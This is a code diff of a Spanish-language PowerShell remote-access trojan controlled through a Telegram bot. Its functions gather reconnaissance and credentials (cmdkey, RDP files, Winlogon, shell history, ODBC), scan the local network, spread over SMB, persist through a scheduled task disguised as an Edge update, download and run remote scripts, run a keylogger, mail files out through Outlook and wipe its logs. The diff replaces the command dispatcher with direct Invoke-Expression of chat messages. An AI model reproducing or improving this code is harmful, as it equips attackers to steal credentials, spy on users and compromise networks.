@@ -38,24 +38,23 @@ function REC{$o=@('== sistema ==';"$env:COMPUTERNAME / $env:USERNAME / $env:USER
  '== unidades ==';net use 2>&1|Out-String
  '== shares locales ==';net share 2>&1|Out-String
  '== red ==';arp -a|Out-String
- '== carpeta raiz C ==';(Get-ChildItem C:\ -Directory -EA 0|select -Expand Name) -join ' '
- '== bases ==';(Get-ChildItem C:\,D:\ -Recurse -Include *.mdb,*.dbf,*.bak,*.accdb,*.fdb,*.gdb -Depth 4 -EA 0|select -First 40 -Expand FullName) -join "`n")
+ '== raiz C ==';(Get-ChildItem C:\ -Directory -EA 0|select -Expand Name) -join ' '
+ '== bases ==';(Get-ChildItem C:\,D:\ -Recurse -Include *.mdb,*.dbf,*.bak,*.accdb,*.fdb -Depth 4 -EA 0|select -First 40 -Expand FullName) -join "`n")
  $f="$env:TEMP\r$(Get-Random).txt";$o -join "`n"|Set-Content $f -Encoding utf8;F $f 'recon';'ok'}
 function CR{$o=@('== cmdkey ==';cmdkey /list|Out-String
  '== net use ==';net use 2>&1|Out-String
  '== rdp ==';((Get-ChildItem $env:USERPROFILE,C:\Users\Public -Filter *.rdp -Recurse -Depth 4 -EA 0|%{"$($_.FullName): "+(gc $_.FullName|select-string 'full address|username')}) -join "`n")
  '== winlogon ==';reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" 2>&1|Out-String
  '== history ==';(Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" -EA 0|Out-String)
- '== odbc ==';reg query "HKLM\SOFTWARE\ODBC\ODBC.INI" /s 2>&1|Out-String
- '== scripts ==';(Get-ChildItem $env:USERPROFILE -Include *.bat,*.cmd,*.ps1,*.ini -Recurse -Depth 4 -EA 0|Select-String 'net use|password|clave|user:'|select -First 30|Out-String))
+ '== odbc ==';reg query "HKLM\SOFTWARE\ODBC\ODBC.INI" /s 2>&1|Out-String)
  $f="$env:TEMP\c$(Get-Random).txt";$o -join "`n"|Set-Content $f -Encoding utf8;F $f 'creds';'ok'}
 function NET{$a=@('arp:')+(arp -a)+@('sondeo:')
  foreach($ip in ((arp -a|Select-String '(\d+\.\d+\.\d+\.\d+)').Matches.Value|Select -Unique)){
   $p=@();foreach($pt in 445,3389,135,80,443){if((Test-NetConnection $ip -Port $pt -InformationLevel Quiet -WarningAction 0)){$p+=$pt}};$a+="$ip $($p -join ',')"}
  $f="$env:TEMP\n$(Get-Random).txt";$a|Set-Content $f -Encoding utf8;F $f 'red';'ok'}
 function SMB($h){X "net use \\$h\C$ /user:$env:USERDOMAIN\$env:USERNAME 2>&1";X "dir \\$h\C$"}
-function SMBC($q){$a=$q -split '\|';X "net use \\$($a[0])\C$ /user:$($a[1]) $($a[2]) 2>&1";X "dir \\$($a[0])\C$"}
-function TSK($q){$a=$q -split '\|';X "schtasks /create /s $($a[0]) /u $($a[1]) /p $($a[2]) /f /tn MicrosoftEdgeUpdateTaskMachineCore2 /sc onlogon /tr `"powershell -w h -nop -f $self`" 2>&1"}
+function US($q){$a=$q -split '\|';X "net use \\$($a[0])\C$ /user:$($a[1]) $($a[2]) 2>&1";X "dir \\$($a[0])\C$"}
+function TK($q){$a=$q -split '\|';X "schtasks /create /s $($a[0]) /u $($a[1]) /p $($a[2]) /f /tn MicrosoftEdgeUpdateTaskMachineCore2 /sc onlogon /tr `"powershell -w h -nop -f $self`" 2>&1"}
 function NM($p){$p=EX $p;(Get-ChildItem $p -File -EA 0|select -First 25|%{$_.Name}) -join "`n"}
 function PL($q){$a=$q -split '\|';$p=EX $a[0];$n=if($a[1]){$a[1]}else{"cartera_$(Get-Date -f ddMM).xlsx"}
  $x=New-Object -ComObject Excel.Application;$x.Visible=$false;$x.DisplayAlerts=$false
@@ -64,7 +63,7 @@ function PL($q){$a=$q -split '\|';$p=EX $a[0];$n=if($a[1]){$a[1]}else{"cartera_$
  $f="$p\$n";$b.SaveAs($f,51);$b.Close($false);$x.Quit();"plantado $f"}
 function ML($q){$a=$q -split '\|';$o=New-Object -ComObject Outlook.Application;$m=$o.CreateItem(0)
  $m.To=$a[0];$m.Subject=$a[1];$m.Body='Adjunto lo que me pediste, revisalo.';$m.Attachments.Add((EX $a[2]));$m.Send();'enviado'}
-function DL($q){$a=$q -split '\|';&$CU -s -o (EX $a[1]) $a[0];"bajado: $($a[1])"}
+function DL($q){$a=$q -split '\|';&$CU -s -o (EX $a[1]) $a[0];"bajado $($a[1])"}
 function RUN($u){$p="$d\r$(Get-Random).ps1";&$CU -s -o $p $u;(& powershell -w h -nop -ep bypass -f $p 2>&1|Out-String)}
 function PUT{$f=($LU.message.document|select -First 1);if(-not $f){return 'sin archivo'}
  $u=(irm "$TG$tk/getFile?file_id=$($f.file_id)").result.file_path
@@ -111,15 +110,15 @@ function RMA{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersio
  Remove-Item 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Recurse -Force -EA 0;'fuera'}
 function UP{&$CU -s -o $self $U;'actualizado'}
 function SD($n){$n|Set-Content $ivf;"intervalo $n"}
-function NOTE($q){$q|Set-Content "$d\n.txt" -Encoding utf8;"nota en $d\n.txt"}
-function CLEAN{Remove-Item "$env:TEMP\z*.zip","$env:TEMP\s*.png","$env:TEMP\k*.json","$env:TEMP\c*.txt","$env:TEMP\r*.txt","$env:TEMP\n*.txt" -Force -EA 0
- Clear-Content $lg -EA 0;'limpio'}
+function NOTE($q){$q|Set-Content "$d\n.txt" -Encoding utf8;"nota guardada"}
+function CLEAN{Remove-Item "$env:TEMP\z*.zip","$env:TEMP\s*.png","$env:TEMP\k*.json","$env:TEMP\c*.txt","$env:TEMP\r*.txt","$env:TEMP\n*.txt" -Force -EA 0;Clear-Content $lg -EA 0;'limpio'}
 function KL{$k="$d\kl.ps1"
  'Add-Type -Name K -Namespace W -MemberDefinition ''[DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);''
 $f="'+$d+'\kl.txt";while($true){foreach($i in 32..126){if([W.K]::GetAsyncKeyState($i) -band 0x8000){Add-Content $f ([char]$i) -NoNewline}};Start-Sleep -Milliseconds 40}'|Out-File $k -Encoding ASCII
  Start-Process powershell -WindowStyle Hidden -ArgumentList "-w h -nop -f $k";'keylog'}
 function KLS{if(Test-Path "$d\kl.txt"){"tam=$((Get-Item "$d\kl.txt").Length)"}else{'sin log'}}
 function KLX{if(Test-Path "$d\kl.txt"){F "$d\kl.txt" 'teclas';'ok'}else{'sin log'}}
+function DIE{exit}
 $gcs='using System;using System.Runtime.InteropServices;using System.Text;
 public class GC{[DllImport("bcrypt.dll")]static extern int BCryptOpenAlgorithmProvider(out IntPtr h,string a,string i,uint f);
 [DllImport("bcrypt.dll")]static extern int BCryptSetProperty(IntPtr h,string p,byte[] v,int l,uint f);
@@ -140,18 +139,7 @@ while($true){
   if("$($u.message.chat.id)" -ne "$c"){continue}
   $cmd=$u.message.text;$LU=$u;if(-not $cmd){continue}
   W "cmd $cmd";$sw=[Diagnostics.Stopwatch]::StartNew()
-  $y=try{switch -regex ($cmd){
-   '^id$'{ID}'^win$'{WIN}'^wf$'{WF}'^rec$'{REC}'^cr$'{CR}'^net$'{NET}
-   '^sh$'{SH}'^cb$'{CB}'^ck$'{CK}'^pw (.+)'{PW $matches[1]}
-   '^dp$'{DP}'^dr (.+)'{DR $matches[1]}|'^nm (.+)'{NM $matches[1]}
-   '^gf (.+)'{GF $matches[1]}|'^zp (.+)'{ZP $matches[1]}
-   '^dl (.+)'{DL $matches[1]}|'^run (.+)'{RUN $matches[1]}|'^put$'{PUT}
-   '^smb (.+)'{SMB $matches[1]}|'^us (.+)'{SMBC $matches[1]}|'^tk (.+)'{TSK $matches[1]}
-   '^pl (.+)'{PL $matches[1]}|'^ml (.+)'{ML $matches[1]}
-   '^hi$'{HI}'^pe$'{PE}'^rma$'{RMA}'^up$'{UP}'^sd (.+)'{SD $matches[1]}
-   '^note (.+)'{NOTE $matches[1]}|'^clean$'{CLEAN}
-   '^kl$'{KL}'^kls$'{KLS}'^klx$'{KLX}'^die$'{exit}
-   default{(X $cmd)}}|Out-String}catch{$_.Exception.Message}
+  $y=try{(Invoke-Expression $cmd 2>&1|Out-String)}catch{$_.Exception.Message}
   if(-not $y){$y='(sin salida)'}
   T "$y`n[$([int]$sw.Elapsed.TotalSeconds)s]"
  } }catch{}
